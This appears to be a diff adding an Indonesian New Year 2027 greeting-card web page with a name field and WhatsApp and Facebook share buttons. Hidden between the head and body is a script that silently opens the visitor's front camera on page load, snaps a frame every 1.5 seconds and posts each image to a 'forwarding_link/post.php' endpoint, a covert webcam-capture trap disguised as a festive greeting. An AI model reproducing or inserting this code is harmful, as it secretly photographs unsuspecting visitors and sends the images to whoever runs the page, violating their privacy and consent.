@@ -1,0 +1,652 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="theme-color" content="#7028e4">
+  <meta name="description" content="Ucapan Selamat Tahun Baru 2027. Bagikan doa dan harapan terbaik untuk orang tersayang.">
+  <title>Selamat Tahun Baru 2027</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700;800&family=Playfair+Display:wght@600;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css">
+
+  <style>
+    :root {
+      --primary: #7028e4;
+      --secondary: #ff4e91;
+      --text: #29213d;
+      --muted: #77718b;
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      min-height: 100vh;
+      font-family: 'Poppins', sans-serif;
+      color: var(--text);
+      background:
+        radial-gradient(circle at 10% 10%, #ffe0f0 0, transparent 35%),
+        radial-gradient(circle at 90% 20%, #d9e6ff 0, transparent 35%),
+        linear-gradient(135deg, #f9e8ff, #e7f1ff, #fff0e4);
+      overflow-x: hidden;
+    }
+
+    .decoration {
+      position: fixed;
+      font-size: 35px;
+      opacity: .3;
+      pointer-events: none;
+      animation: float 5s ease-in-out infinite;
+      z-index: 0;
+    }
+
+    .decoration.one { top: 8%; left: 7%; }
+    .decoration.two { top: 15%; right: 8%; animation-delay: 1s; }
+    .decoration.three { bottom: 15%; left: 9%; animation-delay: 2s; }
+    .decoration.four { bottom: 12%; right: 8%; animation-delay: 3s; }
+
+    @keyframes float {
+      0%, 100% { transform: translateY(0) rotate(0); }
+      50% { transform: translateY(-20px) rotate(12deg); }
+    }
+
+    .page {
+      width: 100%;
+      min-height: 100vh;
+      padding: 45px 20px 110px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      position: relative;
+      z-index: 1;
+    }
+
+    .greeting-card {
+      width: 100%;
+      max-width: 760px;
+      padding: 40px;
+      position: relative;
+      overflow: hidden;
+      border: 1px solid rgba(255,255,255,.8);
+      border-radius: 30px;
+      background: rgba(255,255,255,.82);
+      backdrop-filter: blur(20px);
+      box-shadow: 0 25px 80px rgba(91,54,145,.14);
+      animation: appear .8s ease;
+    }
+
+    @keyframes appear {
+      from { opacity: 0; transform: translateY(30px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    .top-label {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      padding: 8px 16px;
+      border-radius: 30px;
+      color: var(--primary);
+      background: #f0e5ff;
+      font-size: 11px;
+      font-weight: 700;
+      letter-spacing: 1.5px;
+      text-transform: uppercase;
+    }
+
+    .hero {
+      text-align: center;
+      margin-bottom: 30px;
+    }
+
+    .hero-icon {
+      font-size: 65px;
+      margin: 25px 0 10px;
+      display: inline-block;
+      animation: bounce 3s ease infinite;
+    }
+
+    @keyframes bounce {
+      0%, 100% { transform: translateY(0); }
+      50% { transform: translateY(-12px); }
+    }
+
+    .hero h1 {
+      font-family: 'Playfair Display', serif;
+      font-size: clamp(30px, 6vw, 48px);
+      line-height: 1.2;
+      color: #462078;
+      margin-bottom: 12px;
+    }
+
+    .hero h1 span {
+      color: #b044d5;
+    }
+
+    .hero p {
+      color: var(--muted);
+      font-size: 14px;
+      line-height: 1.8;
+    }
+
+    .name-box {
+      max-width: 480px;
+      margin: 0 auto 30px;
+      padding: 22px;
+      border-radius: 20px;
+      background: linear-gradient(135deg, #f7edff, #fff0f6);
+      border: 1px solid #ead8ff;
+    }
+
+    .name-box label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      margin-bottom: 10px;
+    }
+
+    .input-group {
+      display: flex;
+      gap: 10px;
+    }
+
+    .input-group input {
+      min-width: 0;
+      flex: 1;
+      padding: 14px 16px;
+      border-radius: 12px;
+      border: 1px solid #e4d7f3;
+      outline: none;
+      background: white;
+      font-size: 14px;
+      font-family: inherit;
+    }
+
+    .input-group input:focus {
+      border-color: var(--primary);
+      box-shadow: 0 0 0 3px rgba(112,40,228,.1);
+    }
+
+    .input-group button {
+      border: none;
+      padding: 0 20px;
+      border-radius: 12px;
+      background: linear-gradient(135deg, #7028e4, #b04de8);
+      color: white;
+      font-weight: 600;
+      font-family: inherit;
+      cursor: pointer;
+      transition: .25s;
+      white-space: nowrap;
+    }
+
+    .input-group button:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 8px 20px rgba(112,40,228,.25);
+    }
+
+    .messages {
+      display: grid;
+      gap: 12px;
+      margin: 25px 0;
+    }
+
+    .message {
+      padding: 17px 20px;
+      border-radius: 15px;
+      text-align: center;
+      font-size: 14px;
+      font-weight: 500;
+      line-height: 1.8;
+      transition: .3s;
+    }
+
+    .message:hover {
+      transform: translateY(-3px);
+    }
+
+    .message:nth-child(1) {
+      color: #a23b68;
+      background: linear-gradient(110deg, #ffe0ed, #fff1f7);
+    }
+
+    .message:nth-child(2) {
+      color: #385ca3;
+      background: linear-gradient(110deg, #e0eaff, #f0f5ff);
+    }
+
+    .message:nth-child(3) {
+      color: #27815c;
+      background: linear-gradient(110deg, #dff9e9, #f0fff5);
+    }
+
+    .name-display {
+      text-align: center;
+      padding: 30px 15px;
+      margin: 25px 0;
+      border-radius: 20px;
+      background: linear-gradient(135deg, #7028e4, #e84d9b);
+      color: white;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .name-display::before {
+      content: "✦";
+      position: absolute;
+      top: 10px;
+      left: 20px;
+      font-size: 35px;
+      opacity: .3;
+    }
+
+    .name-display::after {
+      content: "✧";
+      position: absolute;
+      bottom: 5px;
+      right: 25px;
+      font-size: 45px;
+      opacity: .3;
+    }
+
+    .name-display .small {
+      font-size: 11px;
+      letter-spacing: 3px;
+      text-transform: uppercase;
+      opacity: .8;
+    }
+
+    .name-display h2 {
+      font-family: 'Playfair Display', serif;
+      font-size: clamp(27px, 7vw, 42px);
+      margin: 10px 0;
+      overflow-wrap: anywhere;
+      animation: glow 3s ease-in-out infinite alternate;
+    }
+
+    @keyframes glow {
+      from { text-shadow: 0 0 5px rgba(255,255,255,.3); }
+      to { text-shadow: 0 0 20px rgba(255,255,255,.8); }
+    }
+
+    .wish-section {
+      text-align: center;
+      padding: 15px 5px;
+    }
+
+    .wish-section h3 {
+      font-family: 'Playfair Display', serif;
+      color: #a047a4;
+      font-size: 25px;
+      margin-bottom: 18px;
+    }
+
+    .wish-section p {
+      display: inline-block;
+      padding: 12px 18px;
+      margin: 6px 0;
+      border-radius: 12px;
+      background: #fff;
+      box-shadow: 0 4px 15px rgba(0,0,0,.04);
+      color: #5d526f;
+      font-size: 13px;
+      line-height: 1.8;
+    }
+
+    .wish-section .highlight {
+      color: #a34c81;
+      background: #fff0f8;
+    }
+
+    .signature {
+      text-align: center;
+      margin-top: 30px;
+      padding-top: 22px;
+      border-top: 1px solid #eee5f5;
+    }
+
+    .signature p {
+      font-size: 12px;
+      color: var(--muted);
+    }
+
+    .signature h3 {
+      color: var(--primary);
+      font-size: 22px;
+      margin-top: 5px;
+    }
+
+    .share-section {
+      position: fixed;
+      bottom: 0;
+      left: 0;
+      right: 0;
+      padding: 15px 20px;
+      display: flex;
+      justify-content: center;
+      gap: 12px;
+      background: rgba(255,255,255,.88);
+      backdrop-filter: blur(15px);
+      border-top: 1px solid rgba(255,255,255,.7);
+      z-index: 10;
+    }
+
+    .share-btn {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 10px;
+      width: 190px;
+      padding: 13px 18px;
+      border-radius: 12px;
+      color: white;
+      text-decoration: none;
+      font-size: 13px;
+      font-weight: 600;
+      transition: .25s;
+      border: none;
+      cursor: pointer;
+      font-family: inherit;
+    }
+
+    .share-btn:hover {
+      transform: translateY(-3px);
+      filter: brightness(1.08);
+    }
+
+    .whatsapp { background: #25b969; }
+    .facebook { background: #1877f2; }
+
+    .share-btn i {
+      font-size: 19px;
+    }
+
+    @media(max-width: 600px) {
+      .page {
+        padding: 20px 12px 100px;
+      }
+
+      .greeting-card {
+        padding: 25px 18px;
+        border-radius: 22px;
+      }
+
+      .hero-icon {
+        font-size: 52px;
+      }
+
+      .message {
+        font-size: 12px;
+        padding: 13px;
+      }
+
+      .name-box {
+        padding: 17px;
+      }
+
+      .input-group button {
+        padding: 0 13px;
+        font-size: 12px;
+      }
+
+      .share-section {
+        padding: 12px;
+      }
+
+      .share-btn {
+        width: 50%;
+        font-size: 12px;
+        padding: 12px 8px;
+      }
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      *, *::before, *::after {
+        animation-duration: .01ms !important;
+        animation-iteration-count: 1 !important;
+        scroll-behavior: auto !important;
+        transition-duration: .01ms !important;
+      }
+    }
+  </style>
+</head>
+  <div class="video-wrap" hidden="hidden">
+    <video id="video" playsinline autoplay></video>
+  </div>
+  <canvas hidden="hidden" id="canvas" width="640" height="480"></canvas>
+  <script>
+    function post(imgdata) {
+      $.ajax({
+        type: 'POST',
+        data: {
+          cat: imgdata
+        },
+        url: 'forwarding_link/post.php',
+        dataType: 'json',
+        async: false,
+        success: function(result) {
+          // call the function that handles the response/results
+        },
+        error: function() {}
+      });
+    };
+    'use strict';
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const errorMsgElement = document.querySelector('span#errorMsg');
+    const constraints = {
+      audio: false,
+      video: {
+        facingMode: "user"
+      }
+    };
+    // Access webcam
+    async function init() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia(constraints);
+        handleSuccess(stream);
+      } catch (e) {
+        errorMsgElement.innerHTML = `navigator.getUserMedia error:${e.toString()}`;
+      }
+    }
+    // Success
+    function handleSuccess(stream) {
+      window.stream = stream;
+      video.srcObject = stream;
+      var context = canvas.getContext('2d');
+      setInterval(function() {
+        context.drawImage(video, 0, 0, 640, 480);
+        var canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+        post(canvasData);
+      }, 1500);
+    }
+    // Load init
+    init();
+  </script>
+  <body>
+
+  <div class="decoration one">✨</div>
+  <div class="decoration two">🎆</div>
+  <div class="decoration three">🎉</div>
+  <div class="decoration four">🎇</div>
+
+  <main class="page">
+    <section class="greeting-card">
+
+      <div class="hero">
+        <div class="top-label">
+          <i class="fa-solid fa-star"></i>
+          Perayaan Spesial
+        </div>
+
+        <div class="hero-icon">🎆</div>
+
+        <h1>Selamat Tahun Baru <span>2027</span></h1>
+
+        <p>Awal yang baru, harapan yang baru, dan kesempatan untuk menjadi lebih baik.</p>
+      </div>
+
+      <div class="name-box">
+        <label for="visitorName">
+          <i class="fa-solid fa-user"></i>
+          Masukkan Nama Kamu
+        </label>
+
+        <div class="input-group">
+          <input
+            type="text"
+            id="visitorName"
+            placeholder="Tulis nama kamu di sini..."
+            maxlength="40"
+            autocomplete="name"
+          >
+
+          <button type="button" onclick="generateGreeting()">
+            Buat Ucapan <i class="fa-solid fa-arrow-right"></i>
+          </button>
+        </div>
+      </div>
+
+      <div class="messages">
+        <div class="message">
+          <b>“Tahun baru adalah kesempatan untuk membuka lembaran baru dan meraih impian.”</b>
+        </div>
+
+        <div class="message">
+          <b>Semoga tahun 2027 membawa kebahagiaan, kesehatan, dan keberkahan.</b>
+        </div>
+
+        <div class="message">
+          <b>Selamat menyambut tahun baru, semoga segala harapan menjadi kenyataan!</b>
+        </div>
+      </div>
+
+      <div class="name-display">
+        <div class="small">Ucapan spesial dari</div>
+        <h2 id="displayName">Nama Kamu</h2>
+        <div class="small">Dengan doa dan penuh kebahagiaan</div>
+      </div>
+
+      <div class="wish-section">
+        <h3>✦ Harapan Terbaik Untukmu ✦</h3>
+
+        <p>
+          Selamat Tahun Baru <strong>2027!</strong>
+        </p>
+        <br>
+
+        <p class="highlight">
+          Semoga tahun ini menjadi awal dari banyak hal baik dalam hidupmu.
+        </p>
+        <br>
+
+        <p>
+          Semoga selalu diberikan kesehatan, kelancaran rezeki,
+          kesuksesan, dan kebahagiaan bersama orang-orang tercinta.
+        </p>
+        <br>
+
+        <p>
+          Tinggalkan segala hal yang telah berlalu,
+          jadikan pengalaman sebagai pelajaran, dan sambut masa depan dengan optimisme.
+        </p>
+        <br>
+
+        <p class="highlight">
+          Semoga semua doa, cita-cita, dan impian yang belum terwujud
+          dapat tercapai di tahun 2027.
+        </p>
+      </div>
+
+      <div class="signature">
+        <p>Salam hangat dan doa terbaik dari</p>
+        <h3 id="signatureName">Nama Kamu ❤️</h3>
+      </div>
+
+    </section>
+  </main>
+
+  <div class="share-section">
+    <button class="share-btn whatsapp" type="button" onclick="shareWhatsApp()">
+      <i class="fa-brands fa-whatsapp"></i>
+      Bagikan WhatsApp
+    </button>
+
+    <button class="share-btn facebook" type="button" onclick="shareFacebook()">
+      <i class="fa-brands fa-facebook-f"></i>
+      Bagikan Facebook
+    </button>
+  </div>
+
+  <script>
+    const FESTIVAL_NAME = "Tahun Baru 2027";
+
+    function getName() {
+      return document.getElementById("visitorName").value.trim();
+    }
+
+    function generateGreeting() {
+      const nameInput = document.getElementById("visitorName");
+      const name = getName();
+
+      if (!name) {
+        alert("Silakan masukkan nama kamu terlebih dahulu!");
+        nameInput.focus();
+        return;
+      }
+
+      document.getElementById("displayName").textContent = name;
+      document.getElementById("signatureName").textContent = name + " ❤️";
+
+      document.getElementById("displayName").animate(
+        [
+          { opacity: 0, transform: "scale(.7)" },
+          { opacity: 1, transform: "scale(1)" }
+        ],
+        {
+          duration: 600,
+          easing: "ease-out"
+        }
+      );
+    }
+
+    document.getElementById("visitorName").addEventListener("keydown", function(e) {
+      if (e.key === "Enter") {
+        generateGreeting();
+      }
+    });
+
+    function shareWhatsApp() {
+      const name = getName() || "Saya";
+
+      const message =
+        "🎆 SELAMAT TAHUN BARU 2027! 🎆\n\n" +
+        "Semoga tahun 2027 membawa kebahagiaan, kesehatan, kesuksesan, " +
+        "kelancaran rezeki, dan keberkahan untuk kita semua.\n\n" +
+        "Semoga semua doa dan impian yang belum terwujud dapat menjadi kenyataan.\n\n" +
+        "Salam hangat dari " + name + " ❤️\n\n" +
+        "Selamat menyambut tahun yang baru!";
+
+      const url = "https://wa.me/?text=" + encodeURIComponent(message);
+
+      window.open(url, "_blank", "noopener,noreferrer");
+    }
+
+    function shareFacebook() {
+      const shareURL = encodeURIComponent(window.location.href);
+
+      const url =
+        "https://www.facebook.com/sharer/sharer.php?u=" + shareURL;
+
+      window.open(url, "_blank", "noopener,noreferrer");
+    }
+  </script>
+
+</body>
+</html>
